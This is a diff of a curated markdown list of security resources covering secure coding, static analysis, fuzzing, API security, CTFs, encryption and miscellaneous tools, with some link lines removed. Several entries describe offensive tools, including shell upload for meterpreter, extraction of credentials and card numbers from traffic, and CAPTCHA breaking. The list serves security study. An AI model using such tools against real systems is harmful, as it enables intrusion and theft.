 - [Ristretto](https://ristretto.group/ristretto.html) is a technique for constructing prime order elliptic curve groups with non-malleable encodings.
 - [SEI CERT C Coding Standard](https://wiki.sei.cmu.edu/confluence/display/c/SEI+CERT+C+Coding+Standard): The C rules and recommendations in this wiki are a work in progress and reflect the current thinking of the secure coding community. Because this is a development website, many pages are incomplete or contain errors. As rules and recommendations mature, they are published in report or book form as official releases. These releases are issued as dictated by the needs and interests of the secure software development community.
   - [MSC24-C. Do not use deprecated or obsolescent functions](https://wiki.sei.cmu.edu/confluence/display/c/MSC24-C.+Do+not+use+deprecated+or+obsolescent+functions)
-  - [US-CERT: memcpy_s() and memmove_s()](https://www.us-cert.gov/bsi/articles/knowledge/coding-practices/memcpy_s%28%29-and-memmove_s%28%29)
 - [Safe C Library](https://github.com/coruus/safeclib): The Safe C Library provides bound checking memory and string functions per ISO/IEC TR24731. These functions are alternative functions to the existing standard C library that promote safer, more secure programming.
 - [Field Experience With Annex K — Bounds Checking Interfaces](http://www.open-std.org/jtc1/sc22/wg14/www/docs/n1967.htm)
 - [TSLint](https://github.com/palantir/tslint): An extensible linter for the TypeScript language.
@@ -3277,7 +3000,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Security Code Review 101](https://medium.com/@paul_io/security-code-review-101-a3c593dc6854)
 - [Elliptic Curve Cryptography Explained](https://fangpenlin.com/posts/2019/10/07/elliptic-curve-cryptography-explained/)
 - [Cheatsheet for finding vulnerable PHP code using grep](https://github.com/dustyfresh/PHP-vulnerability-audit-cheatsheet): This will assist you in the finding of potentially vulnerable PHP code. Each type of grep command is categorized in the type of vulnerabilities you generally find with that function.
-- [How to Process Passwords as a Software Developer](https://dev.to/nathilia_pierce/how-to-process-passwords-as-a-software-developer-3dkh)
 - [QL](https://github.com/Semmle/ql): The libraries and queries that power CodeQL and LGTM.com
 - [Sendy is Insecure](https://victorzhou.com/blog/sendy-recaptcha-security/): How Not to Implement reCAPTCHA
 - Win10 Crypto Vulnerability: [Cheating in Elliptic Curve Billiards 2](https://medium.com/zengo/win10-crypto-vulnerability-cheating-in-elliptic-curve-billiards-2-69b45f2dcab6)
@@ -3290,11 +3012,8 @@ Curated list of public penetration test reports released by several consulting f
 - [shhgit](https://github.com/eth0izzle/shhgit/): Ah [shhgit!](https://www.shhgit.com/) Find GitHub secrets in real time.
 - [A Graduate Course in Applied Cryptography](http://toc.cryptobook.us/)
 - [KaiMonkey](https://github.com/accurics/KaiMonkey): Vulnerable Terraform Infrastructure. KaiMonkey provides example vulnerable infrastructure to help cloud security, DevSecOps and DevOps teams explore and understand common cloud security threats exposed via infrastructure as code.
-- [You don’t need reproducible builds.](https://blog.cmpxchg8b.com/2020/07/you-dont-need-reproducible-builds.html)
 - [Comments on build reproducibility](https://gist.github.com/brl/c55ab5d2633f366b680b5a7cca718f85)
-- DevSecOps – [Integrating Security in the Development Pipeline](https://katanasec.com/devsecops-integrating-security-in-the-development-pipeline/)
 - [SLSA](https://github.com/slsa-framework/slsa): Supply-chain Levels for Software Artifacts, Proposal
-- [DazedAndConfused](https://github.com/salesforce/DazedAndConfused) is a tool to help determine dependency confusion exposure.
 - [Security Scorecards](https://github.com/ossf/scorecard): Security health metrics for Open Source. [Check Documentation](https://github.com/ossf/scorecard/blob/main/docs/checks.md#check-documentation)
 - [kcare-uchecker](https://github.com/cloudlinux/kcare-uchecker): A simple tool to detect outdated shared libraries.
 - [Package Hunter](https://gitlab.com/gitlab-org/security-products/package-hunter): A tool for identifying malicious dependencies via runtime monitoring.
@@ -3310,7 +3029,6 @@ Curated list of public penetration test reports released by several consulting f
 #### SAST
 
 - [Static analysis powered security scanner for your terraform code](https://github.com/liamg/tfsec)
-- [Scan](https://slscan.io/en/latest/) (skæn) is a free open-source security audit tool for modern DevOps teams. [sast-scan](https://github.com/ShiftLeftSecurity/sast-scan): A Free & Open Source DevSecOps Platform.
 - [Coccinelle](https://coccinelle.gitlabpages.inria.fr/website/):  is a program matching and transformation engine which provides the language SmPL (Semantic Patch Language) for specifying desired matches and transformations in C code.
 - [brakeman](https://github.com/presidentbeef/brakeman): A static analysis security vulnerability scanner for Ruby on Rails applications.
 - [How disable comments make static analysis tools worse](https://jfmengels.net/disable-comments/)
@@ -3326,7 +3044,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Source Code Analysis Tools](https://owasp.org/www-community/Source_Code_Analysis_Tools)
 - [COVERITY SCAN](https://scan.coverity.com/)
 - [Trojan Source](https://trojansource.codes/): invisible Source Code Vulnerabilities. [repo](https://github.com/nickboucher/trojan-source)
-- [Warn users when a PR contains some characters](https://pagure.io/pagure/c/8bacd4da4fa6de578b818aa7a4b36bbeaaa243d7?branch=master): Unicode bi-directional characters can be present but unseen and thus missed during the review. With this PR, we create a list of characters that we want to warn the users about if present in a PR. Since that list is configurable, it can be extended as needed/desired.
 - [ikos](https://github.com/NASA-SW-VnV/ikos): Static analyzer for C/C++ based on the theory of Abstract Interpretation.
 - [A Guide On Implementing An Effective SAST Workflow](https://www.anshumanbhartiya.com/posts/sast-workflow)
 
@@ -3372,7 +3089,6 @@ Curated list of public penetration test reports released by several consulting f
 #### Formal Analysis
 
 - [A Formal Analysis of IEEE 802.11's WPA2: Models and Proofs](https://cispa.saarland/group/cremers/tools/tamarin/WPA2/index.html). [paper](https://cispa.saarland/group/cremers/downloads/papers/WPA2-Usenix2020.pdf)/[video](https://2459d6dc103cb5933875-c0245c5c937c5dedcca3f1764ecc9b2f.ssl.cf2.rackcdn.com/sec20/videos/0812/s1_wireless_security/1_sec20winter-paper653-presentation-video-final.mp4)
-- [SCYTHE's Community Threats Repository](https://github.com/scythe-io/community-threats): Share SCYTHE threats with the community. #ThreatThursday adversary emulation plans will be shared here.
 
 #### Fuzzing
 
@@ -3394,12 +3110,10 @@ Curated list of public penetration test reports released by several consulting f
 - [rFuss2](https://github.com/carstein/rfuss2): Simple rust fuzzer
 - [RESTler finds security and reliability bugs through automated fuzzing](https://www.microsoft.com/en-us/research/blog/restler-finds-security-and-reliability-bugs-through-automated-fuzzing/). [RESTler](https://github.com/microsoft/restler-fuzzer): is the first stateful REST API fuzzing tool for automatically testing cloud services through their REST APIs and finding security and reliability bugs in these services. [REST API Fuzz Testing (RAFT)](https://github.com/microsoft/rest-api-fuzz-testing): Source code for self-hosted service developed for Azure, including the API, orchestration engine, and default set of security tools (including MSR's RESTler), that enables developers to embed security tooling into their CI/CD workflows.
 - [Jackalope](https://github.com/googleprojectzero/Jackalope): Binary, coverage-guided fuzzer for Windows and macOS
-- [Dynamic Program Analysis](https://linuxfoundation.org/wp-content/uploads/Dynamic-program-analysis_-LF-Mentorship.pdf) by Dmitry Vyukov:
   - Bug Detection: ASAN, MSAN, TSAN (C++, Go, Java), KCSAN, LSAN, UBSAN
   - Bug Provocation: LibFuzzer (C++ [go, rust]), go-fuzz(go), syzkaller (kernels)
   - Production Hardening: CFI, SafeStack, ShadowCallStack, HWASAN, Memory Tagging(MTE), GWP-ASan, KFENCE
   - Misc: OSS-Fuzz, syzbot, SanitizerCovereage, KCOV,
-- [Fuzzing the Linux Kernel](https://linuxfoundation.org/wp-content/uploads/2021-Linux-Foundation-Mentorship-Series_-Fuzzing-the-Linux-Kernel.pdf) by  Andrey Konovalov.
 - [Fuzzing sockets: Apache HTTP, Part 2: Custom Interceptors](https://securitylab.github.com/research/fuzzing-apache-2/)
 - [AFLplusplus](https://github.com/AFLplusplus/AFLplusplus): The fuzzer afl++ is afl with community patches, qemu 5.1 upgrade, collision-free coverage, enhanced laf-intel & redqueen, AFLfast++ power schedules, MOpt mutators, unicorn_mode, and a lot more!
 - [s a n d s i f t e r](https://github.com/Battelle/sandsifter): The x86 processor fuzzer.
@@ -3419,14 +3133,10 @@ Curated list of public penetration test reports released by several consulting f
 - [Your Comprehensive Web API Design Checklist](https://www.phase2technology.com/blog/your-comprehensive-web-api-design-checklist)
 - [API Security Testing](https://www.testbytes.net/blog/api-security-testing-rules-and-checklist/): Rules And Checklist
 - API Security Testing - How to Hack an API and Get Away with It:
-  - [Part 1 of 3](https://smartbear.com/blog/test-and-monitor/api-security-testing-how-to-hack-an-api-part-1/)
-  - [Part 2 of 3](https://smartbear.com/blog/test-and-monitor/api-security-testing-how-to-hack-an-api-part-2/)
-  - [Part 3 of 3](https://smartbear.com/blog/test-and-monitor/api-security-testing-how-to-hack-an-api-part-3/)
 - [API Security Checklist](https://github.com/shieldfy/API-Security-Checklist): Checklist of the most important security countermeasures when designing, testing, and releasing your API
 - [Istio](https://github.com/istio/istio): An open platform to connect, manage, and secure microservices.
 - [How to contact Google SRE: Dropping a shell in cloud SQL](https://offensi.com/2020/08/18/how-to-contact-google-sre-dropping-a-shell-in-cloud-sql/)
 - [hack-requests](https://github.com/boy-hack/hack-requests): The hack-requests is an http network library for hackers
-- [Free API and Microservice Books](https://apiacademy.co/api-books/)
 - [MindAPI](https://github.com/dsopas/MindAPI): Organize your API security assessment by using MindAPI. It's free and open for community collaboration.
 - [OWASP API Security Project](https://owasp.org/www-project-api-security/)
 - [Here you can find a variaty of resources to help you out on the API security path.](https://dsopas.github.io/MindAPI/references/)
@@ -3492,10 +3202,8 @@ Curated list of public penetration test reports released by several consulting f
 - [Quijote](https://github.com/evilsocket/quijote) is an highly configurable HTTP middleware for API security.
 - [Tool Analysis Result Sheet](https://github.com/JPCERTCC/ToolAnalysisResultSheet) and [guide](https://jpcertcc.github.io/ToolAnalysisResultSheet/), via [Detecting Lateral Movement through Tracking Event Logs](http://www.jpcert.or.jp/english/pub/sr/ir_research.html) by jpcertcc
 - [EKOLABS](https://github.com/ekoparty/ekolabs) tools repo
-- [Vapor PwnedPasswords Provider](https://github.com/joscdk/pwnedpasswords-provider): Package for testing a password against Pwned Passwords V2 API in Vapor
 - [Is my password pwned?](https://github.com/kevlar1818/is_my_password_pwned), [bash script](https://www.james-ridgway.co.uk/blog/pwnedpasswords-sh-a-bash-script-for-searching-troy-hunt-s-pwnedpasswords)
 - [XPoCe](http://newosxbook.com/tools/XPoCe2.html) - XPC Snooping utilties for MacOS and iOS (version 2.0)
-- [Enterprise Password Quality Checking](https://github.com/CboeSecurity/password_pwncheck) using any hash data sources (HaveIBeenPwned lists, et al)
 - [DockerAttack](https://github.com/ZephrFish/DockerAttack): Various Tools and Docker Images
 - [PyREBox](https://github.com/Cisco-Talos/pyrebox) is a Python scriptable Reverse Engineering sandbox
 - [find3](https://github.com/schollz/find3): High-precision indoor positioning framework, version 3
@@ -3518,11 +3226,9 @@ Curated list of public penetration test reports released by several consulting f
 - [PatternAnalyzer](https://github.com/S1ckB0y1337/PatternAnalyzer): The purpose of this application is to analyze and create statistics of repetitive lock patterns that everyday users create and use.
 - [Google Chromium](https://github.com/Eloston/ungoogled-chromium), sans integration with Google
 - [Gammux](https://github.com/carl-mastrangelo/gammux): A Gamma muxing tool. This tool merges two pictures together by splitting them into high and low brightness images.
-- [openvotenetwork](https://git.openprivacy.ca/sarah/openvotenetwork): Implementation of anonymous [Open Vote Network](https://en.wikipedia.org/wiki/Open_vote_network) in go
 - [put2win](https://github.com/sysdevploit/put2win): Script to automatize shell upload by PUT HTTP method to get meterpreter
 - [Tools by Morphus Labs](https://morphuslabs.com/tools/home)
 - [Stratosphere IPS](https://www.stratosphereips.org/)
-- [Convert nmap Scans into Beautiful HTML Pages](https://members.rootsh3ll.com/t/convert-nmap-scans-into-beautiful-html-pages/255)
 - [NMapGUI](https://github.com/danicuestasuarez/NMapGUI): Advanced Graphical User Interface for NMap
 - [GeoInt](https://cse.google.com/cse?cx=015328649639895072395:sbv3zyxzmji#gsc.tab=0)
 - [python-nubia](https://github.com/facebookincubator/python-nubia/): A command-line and interactive shell framework.
@@ -3539,7 +3245,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Command-Line Snippets](https://snippets.shodan.io/): A place to share useful, one-line commands that make your life easier.
 - [IP-to-ASN - Team Cymru](https://www.team-cymru.com/IP-ASN-mapping.html)
 - [4nonimizer](https://github.com/Hackplayers/4nonimizer): A bash script for anonymizing the public IP used to browsing Internet, managing the connection to TOR network and to different VPNs providers (OpenVPN).
-- [free Entropy Service](https://rng.13-37.org/).
 - [Correct Horse Battery Staple](http://correcthorsebatterystaple.net/): Secure password generator to help keep you safer online. [code](https://bitbucket.org/jvdl/correcthorsebatterystaple)
 - [CorrectHorse](https://github.com/artgromov/CorrectHorse): random secure password generator.
 - [XKCD-password-generator](https://github.com/redacted/XKCD-password-generator): Generate secure multiword passwords/passphrases, inspired by XKCD
@@ -3559,11 +3264,8 @@ Curated list of public penetration test reports released by several consulting f
 - [DarkNet_ChineseTrading](https://github.com/aoii103/DarkNet_ChineseTrading)
 - [mXtract](https://github.com/rek7/mXtract): Memory Extractor & Analyzer.
 - [commando-vm](https://github.com/fireeye/commando-vm): a fully customized, Windows-based security distribution for penetration testing and red teaming.
-  - [commando packages](https://github.com/mandiant/commando-vm/blob/master/packages.csv)
 - [Introducing Inkdrop 4](https://blog.inkdrop.info/introducing-inkdrop-4-9d0c63de16d2)
 - [AntiCheat-Testing-Framework](https://github.com/niemand-sec/AntiCheat-Testing-Framework): Framework to test any Anti-Cheat on the market. This can be used as Template or Code Base to test any Anti-Cheat and learn along the way. All this code is the result of a research done for Recon2019 (Montreal).
-- IronPython, darkly: [how we uncovered an attack on government entities in Europe](http://blog.ptsecurity.com/2019/07/ironpython-darkly-how-we-uncovered.html)
-- [inlets](https://github.com/alexellis/inlets): Expose your local endpoints to the Internet
 - Papers released by the Intelstorm Team[papers](https://github.com/intelstormteam/Papers)
 - [Pwnagotchi](https://github.com/evilsocket/pwnagotchi): (⌐■_■) - Deep Reinforcement Learning vs WiFI
 - [spyse.py](https://github.com/zeropwn/spyse.py): Python API wrapper and command-line client for the tools hosted on spyse.com.
@@ -3571,11 +3273,9 @@ Curated list of public penetration test reports released by several consulting f
 - [Open Steno Project](http://www.openstenoproject.org/) was founded by stenographer Mirabai Knight as a reaction to the closed down, proprietary nature of the court reporting industry.
 - [Machine Learning on Encrypted Data Without Decrypting It](https://juliacomputing.com/blog/2019/11/22/encrypted-machine-learning.html)
 - [0bin](https://github.com/sametmax/0bin): Client side encrypted pastebin.
-- [Raspberry pi as poor man’s hardware hacking tool](https://payatu.com/blog/Arun-Magesh/using-rasberrypi-as-poor-mans-hardware-hacking-tool)
 - [usbkill](https://github.com/hephaest0s/usbkill): is an anti-forensic kill-switch that waits for a change on your USB ports and then immediately shuts down your computer.
 - [gs-transfer](https://github.com/hackerschoice/gs-transfer): Secure File Transfer via Global Socket Bounce Network.
 - [CORE](https://github.com/coreemu/core): The Common Open Research Emulator (CORE) is a tool for emulating networks on one or more machines.
-- [VoightKampff](https://bitbucket.org/Pirates-of-Silicon-Hills/voightkampff/src/master/): Beating Google ReCaptcha and the funCaptcha using AWS Rekognition.
 - [John the Ripper in the cloud](https://www.openwall.com/john/cloud/): John the Ripper jumbo supports hundreds of hash and cipher types.
 - [SpamCop](https://www.spamcop.net/) is the premier service for reporting spam.
 - [vector-edk](https://github.com/hackedteam/vector-edk): EFI Development Kit.
@@ -3588,7 +3288,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Unit 42 Public Tools Repo](https://github.com/pan-unit42/public_tools): Listing of tools released by Palo Alto Networks Threat Intelligence team.
 - [glsnip](https://github.com/bradwood/glsnip): copy and paste across machines
 - [CERTrating](https://certrating.it/)  is the first tool to assess the Maturity Level of CERTs and their services. News: [CERTrating a new Tool to evaluate CERT/CSIRT maturity level](https://securityaffairs.co/wordpress/93705/hacking/certrating-tool.html)
-- [Cybersecurity Maturity Model Certification (CMMC)](https://www.acq.osd.mil/cmmc/)
 - [What is the Cybersecurity Maturity Model Certification (CMMC)](https://logit.io/blog/post/what-is-cmmc)
 - [Who needs to have Cybersecurity Maturity Model Certification (CMMC)](https://logit.io/blog/post/who-needs-cmmc-certification)
 - [Security Tools](https://www.rediris.es/cert/tools/): Most of the links listed here goes to the original sites.
@@ -3598,7 +3297,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Pybull](https://github.com/sumana2001/Pybull): Contains some cool python projects. It is 100% python coded. Have fun see_no_evil
 - [dfss](https://github.com/area31/dfss): Daemon for sense of security. Shutdown or reboot your computer, like a "[USBKILL](https://area31.net.br/wiki/DFSS_USBkiller)".
 - [Gamifying machine learning for stronger security and AI models](https://www.microsoft.com/security/blog/2021/04/08/gamifying-machine-learning-for-stronger-security-and-ai-models/): [CyberBattleSim](https://github.com/microsoft/CyberBattleSim): An experimentation and research platform to investigate the interaction of automated agents in an abstract simulated network environments.
-- [BashScan](https://github.com/astryzia/BashScan): is a port scanner built to utilize /dev/tcp for network and service discovery on systems that have limitations or are otherwise unable to use alternative scanning solutions such as nmap.
 - [python-libnessus](https://github.com/savon-noir/python-libnessus): Python Nessus Library - libnessus is a python library to enable devs to chat with nessus XMLRPC API, parse, store and diff scan results. It's wonderful.
 - [NFIQ2](https://github.com/usnistgov/NFIQ2): Biometric fingerprint image quality assessment tool.
 - [Beta](https://github.com/DidierStevens/Beta): Beta versions of Didier Stevens's software
@@ -3637,10 +3335,7 @@ Curated list of public penetration test reports released by several consulting f
 
 #### Search Engines
 
-- [DarkSearch](https://darksearch.io/): [The 1st real Dark Web search engine (Darksearch vs Ahmia)](https://medium.com/@darksearch/darksearch-the-1st-real-search-engine-dark-web-darksearch-vs-ahmia-84852fd4c51b)
-- [Search engines for Hackers](https://twitter.com/trimstray/status/1194515305306955776):
   - [censys.io](https://censys.io)
-  - [shodan.io](https://shodan.io)
     - [TriOp](https://untrustednetwork.net/en/triop/): Tool for quickly gathering statistical information from Shodan.io [repo](https://github.com/NettleSec/TriOp)
   - [viz.greynoise.io](https://viz.greynoise.io)
   - [zoomeye.org](https://zoomeye.org)
@@ -3653,7 +3348,6 @@ Curated list of public penetration test reports released by several consulting f
   - [thispersondoesnotexist.com](https://thispersondoesnotexist.com)
   - [osintframework.com](https://osintframework.com)
   - [NAPALM FTP Indexer](https://www.searchftps.net/) lets you search and download files located on public FTP servers. The most advanced FTP Search Engine service maintained by members.
-- [Insecam](https://www.insecam.org/): Network live IP video cameras directory.
 - [Shodan](https://www.shodan.io/): is the world's first search engine for Internet-connected devices. [Shodan 2000](https://2000.shodan.io/)
 - [CriminalIP](https://www.criminalip.io/): Criminal IP is a specialized Cyber Threat Intelligence (CTI) search engine that allows users to search for various security-related information such as malicious IP addresses, domains, banners, etc. It can be widely integrated
 
@@ -3667,18 +3361,15 @@ Curated list of public penetration test reports released by several consulting f
 - [PCredz](https://github.com/lgandx/PCredz): This tool extracts Credit card numbers, NTLM(DCE-RPC, HTTP, SQL, LDAP, etc), Kerberos (AS-REQ Pre-Auth etype 23), HTTP Basic, SNMP, POP, SMTP, FTP, IMAP, etc from a pcap file or from a live interface.
 - [uncaptcha2](https://github.com/ecthros/uncaptcha2): defeating the latest version of ReCaptcha with 91% accuracy
 - [Nefarious LinkedIn](https://github.com/dandrews/nefarious-linkedin): A look at how LinkedIn spies on its users.
-- [ProtonVPN-CLI](https://github.com/ProtonVPN/linux-cli): Linux command-line client for ProtonVPN. Written in Python.
 - [Nebula](https://github.com/slackhq/nebula): A scalable overlay networking tool with a focus on performance, simplicity and security. [Introducing Nebula](https://slack.engineering/introducing-nebula-the-open-source-global-overlay-network-from-slack/)
 - [AirVPN](https://airvpn.org/) A VPN based on OpenVPN and operated by activists and hacktivists in defence of net neutrality, privacy and against censorship.
 - [Build your own private WireGuard VPN with PiVPN](https://www.jeffgeerling.com/blog/2023/build-your-own-private-wireguard-vpn-pivpn).
 
 #### Secure Sharing
 
-- [CryFS](https://www.cryfs.org/comparison/): Keep your data safe in the cloud. [code](https://github.com/cryfs/cryfs)
 - [Cryptomator](https://cryptomator.org/): Multi-platform transparent client-side encryption of your files in the cloud. [code](https://github.com/cryptomator/cryptomator)
 - [VeraCrypt](https://www.veracrypt.fr/en/Home.html): is a free open source disk encryption software for Windows, Mac OSX and Linux.
 - [CipherShed](https://www.ciphershed.org/): is a program that can be used to create encrypted files or encrypt entire drives (including USB flash drives and external HDDs). [code](https://github.com/CipherShed/CipherShed)
-- [Boxcryptor](https://www.boxcryptor.com/en/): Security for your Cloud.
 - [Nextcloud E2E](https://github.com/nextcloud/end_to_end_encryption_rfc): End-to-end encryption RFC. Some old news [about it](https://www.bitblokes.de/end-to-end-verschluesselung-e2e-nextcloud-14/)
 - [DiskCryptor](https://www.diskcryptor.org/) is an open encryption solution that offers encryption of all disk partitions, including the system partition. [code](https://github.com/DavidXanatos/DiskCryptor)
 - [ProjectSend](https://github.com/projectsend/projectsend) is a free, open source software that lets you share files with your clients, focused on ease of use and privacy. It supports clients groups, system users roles, statistics, multiple languages, detailed logs... and much more!
@@ -3698,8 +3389,6 @@ Curated list of public penetration test reports released by several consulting f
 - [Write-ups for crackmes and CTF challenges](https://github.com/eleemosynator/writeups) by eleemosynator
 - [pwntools](https://github.com/Gallopsled/pwntools): CTF framework and exploit development library
 - [google-ctf](https://github.com/google/google-ctf)
-- [Pwn2Win 2018](https://www.reddit.com/r/securityCTF/comments/a2q4oj/pwn2win_2018_unsolved_tasks_part_1/). [unsolved](https://static.pwn2win.party/unsolved-pt1.txt)
-- [Leap Security](https://leapsecurity.io/)
 - [35c3ctf-challs](https://github.com/niklasb/35c3ctf-challs)
 - [ctf-tasks](https://github.com/j00ru/ctf-tasks): An archive of low-level CTF challenges developed over the years.
 - [$50 million CTF Writeup](https://github.com/manoelt/50M_CTF_Writeup).
@@ -3709,10 +3398,8 @@ Curated list of public penetration test reports released by several consulting f
 - [BalsnCTF-2019](https://github.com/CykuTW/My-CTF-Challenges) by CykuTW
 - [HackTheBox CTF Cheatsheet](https://github.com/Ignitetechnologies/HackTheBox-CTF-Writeups): This cheasheet is aimed at the CTF Players and Beginners to help them sort Hack The Box Labs on the basis of Operating System and Difficulty.
 - [Mumbai:1 Vulnhub Walkthrough](https://www.hackingarticles.in/)
-- [0x0G 2020 CTF](https://findaflag.net/challenges/)
 - [FIRST SecLounge CTF 2020 Solutions](https://cujo.com/first-seclounge-ctf-2020-solutions/)
 - [Hitcon2017CTF - 家徒四壁~Everlasting Imaginative Void~](https://ulexec.github.io/ulexec.github.io/writeup/2017/11/03/HitconCTF2017-Everlasting-Imaginative-Void.html)
-- [r2dec](https://ctf.radare.org/welcome.html)
 - [SASatHome](https://twitter.com/TheSAScon/status/1311585618250682370)
 - [Crypton](https://github.com/ashutosh1206/Crypton): Library consisting of explanation and implementation of all the existing attacks on various Encryption Systems, Digital Signatures, Key Exchange, Authentication methods along with example challenges from CTFs.
 - [Bash injection without letters or numbers - 33c3ctf hohoho](https://www.youtube.com/watch?v=6D1LnMj0Yt0&feature=youtu.be)
@@ -3726,12 +3413,9 @@ Curated list of public penetration test reports released by several consulting f
 - [DEF CON CTF 2021 QUALS](https://oooverflow.io/dc-ctf-2021-quals/) and [finals](https://oooverflow.io/dc-ctf-2021-finals/), [files](https://github.com/o-o-overflow)
 - [eDump](https://oxidized-scissor-607.notion.site/Write-up-eDump-0018085e506548e7b0d9cfbf517799a8)
 - [HITB SECCCONF EDU CTF 2021](https://github.com/HITB-CyberWeek/hitbsecconf-ctf-2021): Developed with ￼ by Hackerdom team and HITB.
-- [Planilhas Baby](https://bigous.me/write-ups/latinoware2021/planilhasbaby.html) - Latinoware CTF 2021
-- [CTF KAVACON 21 – LUZ ROJA, LUZ VERDE](https://dragonsec.info/2021/10/21/ctf-kavacon-21-luz-roja-luz-verde/)
 - [RET2 WarGames](https://wargames.ret2.systems/)
 - (es) [CTF: Aprende «hacking» jugando](https://www.sothis.tech/capture-the-flag-aprende-hacking-jugando/)
 - (es) [HackLab #1](http://labs.gf0s.com/R1cde3/r1-index.html)
-- [Penetration testing laboratories "Test lab"](https://lab.pentestit.ru/) emulate an IT infrastructure of real companies and are created for a legal pen testing and improving penetration testing skills.
 - [Solving Zden’s “1BiTCoiN WHiTe PaPeR” Puzzle](https://jtobcat.medium.com/solving-zdens-1bitcoin-white-paper-puzzle-6ffa4963e1a2)
 - [Metasploitable3](https://github.com/rapid7/metasploitable3): is a VM that is built from the ground up with a large amount of security vulnerabilities.
 
@@ -3750,7 +3434,6 @@ Curated list of public penetration test reports released by several consulting f
 ### General
 
 - [Explain Shell](https://explainshell.com)
-- [Examples of regular expressions](https://support.google.com/a/answer/1371417?hl=en)
 - [A tcpdump Tutorial and Primer with Examples](https://danielmiessler.com/study/tcpdump/)
 - [Capture WiFi / WLAN / 802.11 Probe Request with tcpdump](http://robinhenniges.com/en/capture-probe-request-tcpdump-wlan-wifi)
 - [A curated list of awesome Threat Intelligence resources](https://github.com/hslatman/awesome-threat-intelligence)
@@ -3774,12 +3457,10 @@ Curated list of public penetration test reports released by several consulting f
 - [SwiftFilter](https://github.com/SwiftOnSecurity/SwiftFilter): Exchange Transport rules to detect and enable response to phishing
 - [The Illustrated TLS Connection](https://tls.ulfheim.net/): Every Byte Explained and [The New Illustrated TLS Connection](https://tls13.ulfheim.net/)
 - [Practical Cryptography](http://practicalcryptography.com/)
-- [Thieves and Geeks: Russian and Chinese Hacking Communities](https://www.recordedfuture.com/russian-chinese-hacking-communities/)
 - [ephemera-miscellany](https://github.com/1337list/ephemera-miscellany): Ephemera and other documentation associated with the 1337list project.
 - [CleverHans](https://github.com/tensorflow/cleverhans): An adversarial example library for constructing attacks, building defenses, and benchmarking both
 - [HTTP/3 Explained](https://daniel.haxx.se/blog/2018/11/26/http3-explained/) - [github](https://github.com/bagder/http3-explained)/[http2 explained](https://daniel.haxx.se/http2/) - [github](https://github.com/bagder/http2-explained)
 - [security](https://github.com/tc39/security): Discussion area for security aspects of ECMAScript
-- [Template for Data Protection Impact Assessment (DPIA)](https://iapp.org/resources/article/template-for-data-protection-impact-assessment-dpia/)
 - [hash collisions](https://github.com/corkami/pocs/blob/master/collisions/README.md) exploitation and other [pocs](https://github.com/corkami/pocs), a [script to collide PDFs](https://github.com/corkami/pocs/commit/3832f62d8aad64d541c5d1fee755f30c44535374)
 - [Shodan - A tool for Security and Market Research](http://aliarsalankazmi.github.io/blog_DA/posts/r/2017/11/21/shodan-r-market-security-research.html)
 - [Engineering Security](https://www.cs.auckland.ac.nz/~pgut001/pubs/book.pdf): general book about a range of topics in security.
@@ -3793,15 +3474,12 @@ Curated list of public penetration test reports released by several consulting f
 - [ZigDiggity](https://github.com/BishopFox/zigdiggity): A ZigBee hacking toolkit by Bishop Fox.
 - [Bolstering Security with Cyber Intelligence](https://insights.sei.cmu.edu/sei_blog/2019/10/bolstering-security-with-cyber-intelligence.html)
 - [Resources-for-Beginner-Bug-Bounty-Hunters](https://github.com/nahamsec/Resources-for-Beginner-Bug-Bounty-Hunters): A list of resources for those interested in getting started in bug bounties
-- [THE DEFINITIVE GUIDE TO ENCRYPTION KEY MANAGEMENT FUNDAMENTALS](https://info.townsendsecurity.com/definitive-guide-to-encryption-key-management-fundamentals)
 - [Explanatory Reportto the Additional Protocol to the Convention on Cybercrime](https://rm.coe.int/ida/DisplayDCTMContent?documentId=09000016800d37ae)
 - [PAN-OS GlobalProtect Portal Scanner](https://github.com/noperator/panos-scanner): Determine the Palo Alto PAN-OS software version of a remote GlobalProtect portal or management interface.
 - [Thomas Roccia's #100DaysOfCode challenge](https://medium.com/@tom_rock/100daysofcode-challenge-8915947cc6b9#8b25): IDA pro and a lot of another things.
 - [Audi A7 2014 MMI Mishandles the Format-string Specifiers](https://tiger-team-1337.blogspot.com/2020/10/audi-a7-2014-mmi-mishandles-format.html)
-- (pt-br) [BoF + Sockets + Erros de Codificação com o Python3](https://diegoalbuquerque.github.io/bof-socket-python3.html)
 - [Yet another SIP003 plugin for shadowsocks, based on v2ray](https://github.com/shadowsocks/v2ray-plugin): A SIP003 plugin based on v2ray
 - [Information Security related Mind Maps](http://www.amanhardikar.com/mindmaps.html)
-- [List of Rainbow Tables](https://project-rainbowcrack.com/table.htm)
 - [Do you hear what I hear? A cyberattack.](https://www.cylab.cmu.edu/news/2021/07/30-sonification.html): CyLab’s Yang Cai is turning network traffic data into music.
 - [Ghost in the ethernet optic](https://blog.benjojo.co.uk/post/smart-sfp-linux-inside): A few months ago I stumbled on a tweet pointing out a kind of SFP optic that claimed to be smart, made by a Russian company Plumspace.
 - [Institute for Security and Technology](https://securityandtechnology.org/about-ist/): builds solutions to enhance the security of the global commons. Our goal is to provide the tools and insights needed for companies and governments to outpace emerging global security threats. Our non-traditional approach has a bias towards action, as we build trust across domains, provide unprecedented access, and deliver and implement solutions.
@@ -3818,7 +3496,6 @@ Curated list of public penetration test reports released by several consulting f
 - [rot8000](http://rot8000.com/Index): rot13 for the Unicode generation ([github](https://github.com/rottytooth/rot8000))
 - [Reverse Engineering Pokémon GO Plus](https://tinyhack.com/2018/11/21/reverse-engineering-pokemon-go-plus/): TL;DR; You can clone a Pokemon GO Plus device that you own. [pgpemu](https://github.com/yohanes/pgpemu): github repo.
 - [grugq quotes](https://gist.github.com/0xdabbad00/18c4743455022109e69cca1de11e9cb6)
-- [Pivots & Payloads Board Game](https://www.sans.org/webcasts/introducing-pen-test-poster-pivots-payloads-board-game-109505): Introducing the NEW SANS Pen Test Poster by SANS Institute
 - [Chess Steganography](https://incoherency.co.uk/chess-steg/)
 - [Enigma, the Bombe, and Typex](https://github.com/gchq/CyberChef/wiki/Enigma,-the-Bombe,-and-Typex)
 - (pt-br) [Ícone da criptografia na 2ª Guerra Mundial, máquina Enigma tem exemplar no Brasil](https://revistagalileu.globo.com/Sociedade/Historia/noticia/2019/09/icone-da-criptografia-na-2-guerra-mundial-maquina-enigma-tem-exemplar-no-brasil.html)
@@ -3829,7 +3506,6 @@ Curated list of public penetration test reports released by several consulting f
